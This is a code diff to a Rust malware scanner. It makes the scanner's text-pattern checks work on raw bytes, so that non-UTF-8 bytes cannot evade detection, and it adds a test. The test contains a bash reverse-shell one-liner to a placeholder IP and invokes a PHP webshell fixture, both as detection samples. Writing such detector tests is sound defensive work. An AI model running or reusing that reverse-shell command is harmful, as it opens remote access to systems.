@@ -10,7 +10,7 @@
 use chrono::{DateTime, Utc};
 use flate2::read::DeflateDecoder;
 use rayon::prelude::*;
-use regex::Regex;
+use regex::bytes::Regex;
 use serde::{Deserialize, Serialize};
 use std::collections::{HashMap, HashSet};
 use std::fs;
@@ -377,18 +377,17 @@ impl SbkScanner {
         }
 
         // Stage 3: Text / Script / Polymorphic Invariant Pattern Inspection
-        if let Ok(text) = std::str::from_utf8(bytes) {
-            for (id, cat, level, re, desc) in &self.patterns {
-                if re.is_match(text) {
-                    out.push(Detection {
-                        rule_id: (*id).into(),
-                        category: (*cat).into(),
-                        level: *level,
-                        target: path.display().to_string(),
-                        detail: (*desc).into(),
-                        blake3: Some(hash.clone()),
-                    });
-                }
+        // Byte regexes: a stray non-UTF-8 byte must not switch these checks off.
+        for (id, cat, level, re, desc) in &self.patterns {
+            if re.is_match(bytes) {
+                out.push(Detection {
+                    rule_id: (*id).into(),
+                    category: (*cat).into(),
+                    level: *level,
+                    target: path.display().to_string(),
+                    detail: (*desc).into(),
+                    blake3: Some(hash.clone()),
+                });
             }
         }
 
@@ -1173,6 +1172,16 @@ mod tests {
         assert!(v.cloak_with_hwn_decoy);
 
         let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn text_patterns_are_not_hidden_by_non_utf8_bytes() {
+        let sc = SbkScanner::new();
+        let mut php = crate::fixtures::php_webshell(crate::fixtures::PhpSample::EvalB64PostX);
+        php.push(0xff);
+        assert!(sc.scan_bytes(Path::new("a.php"), &php).iter().any(|d| d.rule_id == "SBK-WEBSHELL-PHP"));
+        let sh = b"\xff\xfe#!/bin/sh\nbash -i >& /dev/tcp/198.51.100.1/4444 0>&1\n";
+        assert!(sc.scan_bytes(Path::new("a.sh"), sh).iter().any(|d| d.rule_id == "SBK-REVSHELL"));
     }
 
     #[test]
